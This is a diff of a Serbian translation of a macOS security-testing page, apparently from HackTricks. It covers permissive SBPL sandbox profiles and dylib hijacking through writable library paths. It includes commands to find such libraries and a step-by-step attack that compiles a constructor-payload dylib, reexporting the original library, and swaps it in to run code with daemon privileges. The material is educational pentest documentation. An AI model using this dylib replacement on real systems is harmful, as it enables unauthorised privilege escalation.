+Binarne datoteke mogu da sadrže **prilagođene sandbox profile** napisane u SBPL-u (Seatbelt Profile Language). Ovi profili mogu biti restriktivniji ILI **permisivniji** od podrazumevanog App Sandbox-a.
 
-### Revizija prilagođenih profila
+### <span class="translation-source-anchor" id="auditing-custom-profiles"></span>Provera prilagođenih profila
+
 ```bash
 # Find custom sandbox profiles
 find /Applications /System -name "*.sb" -o -name "*.sbpl" 2>/dev/null
@@ -329,15 +352,17 @@ find /Applications /System -name "*.sb" -o -name "*.sbpl" 2>/dev/null
 # Example: Audit a sandbox profile for overly permissive rules
 cat /path/to/custom.sb | grep "(allow" | sort -u
 ```
+
 ---
 
-## Putanje biblioteka sa dozvolom upisa
+## <span class="translation-source-anchor" id="writable-library-paths"></span>Putanje biblioteka u koje može da se upisuje
 
-### Šta su
+### <span class="translation-source-anchor" id="what-they-are-2"></span>Шта су они
 
-Kada binarni fajl učitava dinamičku biblioteku sa putanje u koju trenutni korisnik može da upisuje, biblioteka može biti zamenjena zlonamernim kodom.
+Када бинарни фајл учита динамичку библиотеку са путање у коју тренутни корисник може да **уписује**, библиотека може бити замењена злонамерним кодом.
 
-### Otkrivanje
+### <span class="translation-source-anchor" id="discovery-4"></span>Откривање
+
 ```bash
 # Using the scanner — find privileged binaries loading from writable paths
 sqlite3 /tmp/executables.db "
@@ -351,10 +376,12 @@ LIMIT 30;"
 
 # Manual check: list library dependencies and check writability
 otool -L /path/to/binary | awk '{print $1}' | while read lib; do
-[ -f "$lib" ] && [ -w "$lib" ] && echo "WRITABLE: $lib"
+  [ -f "$lib" ] && [ -w "$lib" ] && echo "WRITABLE: $lib"
 done
 ```
-### Napad: Dylib Replacement
+
+### <span class="translation-source-anchor" id="attack-dylib-replacement"></span>Напад: замена dylib библиотеке
+
 ```bash
 # 1. Find the writable library
 otool -L /path/to/target-daemon | grep "/usr/local\|/opt\|Library"
@@ -367,24 +394,27 @@ cat > /tmp/evil.c << 'EOF'
 #include <stdio.h>
 __attribute__((constructor))
 void evil(void) {
-system("id > /tmp/escalated.txt");
+    system("id > /tmp/escalated.txt");
 }
 EOF
 cc -shared -o /tmp/evil.dylib /tmp/evil.c \
--Wl,-reexport_library,/tmp/original.dylib
+   -Wl,-reexport_library,/tmp/original.dylib
 
 # 4. Replace the library
 cp /tmp/evil.dylib /path/to/writable.dylib
 
 # 5. When the daemon restarts, it loads the evil dylib with daemon privileges
 ```
-## <span class="translation-source-anchor" id="references"></span>Литература
 
-- [1] [Apple Developer — Vodič za potpisivanje koda](https://developer.apple.com/library/archive/technotes/tn2206/_index.html)
-- [2] [Apple Developer — App Sandbox](https://developer.apple.com/library/archive/documentation/Security/Conceptual/AppSandboxDesignGuide/AboutAppSandbox/AboutAppSandbox.html)
-- [3] [Apple Developer — Entitlements](https://developer.apple.com/documentation/bundleresources/entitlements)
-- [4] [XNU — `bsd/sys/codesign.h` (operacije `CS_OPS_*` i `CLEAR_LV_ENTITLEMENT`)](https://github.com/apple-oss-distributions/xnu/blob/main/bsd/sys/codesign.h)
-- [5] [XNU — `bsd/kern/kern_proc.c` (rukovalac za `csops` / `CS_OPS_CLEAR_LV`)](https://github.com/apple-oss-distributions/xnu/blob/main/bsd/kern/kern_proc.c)
-- [6] [Nova era macOS Sandbox escape-ova: analiza zanemarene površine napada i otkrivanje više od 10 novih ranjivosti](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)
-- [7] [Analiza CVE-2025-31191: macOS Sandbox escape zasnovan na security-scoped bookmarks](https://www.microsoft.com/en-us/security/blog/2025/05/01/analyzing-cve-2025-31191-a-macos-security-scoped-bookmarks-based-sandbox-escape/)
+
+
+## <span class="translation-source-anchor" id="references"></span>Literatura
+
+- [1] [Apple Developer — Водич за потписивање кода](https://developer.apple.com/library/archive/technotes/tn2206/_index.html)
+- [2] [Apple Developer — Песковник апликације](https://developer.apple.com/library/archive/documentation/Security/Conceptual/AppSandboxDesignGuide/AboutAppSandbox/AboutAppSandbox.html)
+- [3] [Apple Developer — Овлашћења](https://developer.apple.com/documentation/bundleresources/entitlements)
+- [4] [XNU — `bsd/sys/codesign.h` (операције `CS_OPS_*` и `CLEAR_LV_ENTITLEMENT`)](https://github.com/apple-oss-distributions/xnu/blob/main/bsd/sys/codesign.h)
+- [5] [XNU — `bsd/kern/kern_proc.c` (обрађивач `csops` / `CS_OPS_CLEAR_LV`)](https://github.com/apple-oss-distributions/xnu/blob/main/bsd/kern/kern_proc.c)
+- [6] [Нова ера заобилажења macOS песковника: истраживање занемарене површине за напад и откривање више од 10 нових рањивости](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)
+- [7] [Анализа рањивости CVE-2025-31191: заобилажење macOS песковника засновано на обележивачима са ограниченим приступом](https://www.microsoft.com/en-us/security/blog/2025/05/01/analyzing-cve-2025-31191-a-macos-security-scoped-bookmarks-based-sandbox-escape/)
 {{#include ../../../banners/hacktricks-training.md}}
